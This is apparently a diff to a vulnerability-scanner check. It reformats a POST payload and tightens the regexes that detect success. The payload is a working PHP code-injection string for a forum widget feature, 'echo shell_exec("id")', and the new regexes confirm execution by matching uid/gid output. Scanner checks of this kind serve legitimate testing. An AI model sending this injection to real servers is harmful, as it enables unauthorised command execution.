@@ -35,15 +35,15 @@ payloads:
               ports:
                 - 80
                 - 443
-          data:
-            "subWidgets[0][template]": "widget_php"
-            "subWidgets[0][config][code]": 'echo shell_exec("id"); exit;'
+        data:
+          "subWidgets[0][template]": "widget_php"
+          "subWidgets[0][config][code]": 'echo shell_exec("id"); exit;'
         response:
           condition_type: and
           conditions:
             status_code:
-              regex: "200"
+              regex: '\A200\Z'
               reverse: false
             content:
-              regex: gid
+              regex: '\buid=\d+(?:\([^()\r\n]+\))?\s+gid=\d+(?:\([^()\r\n]+\))?'
               reverse: false
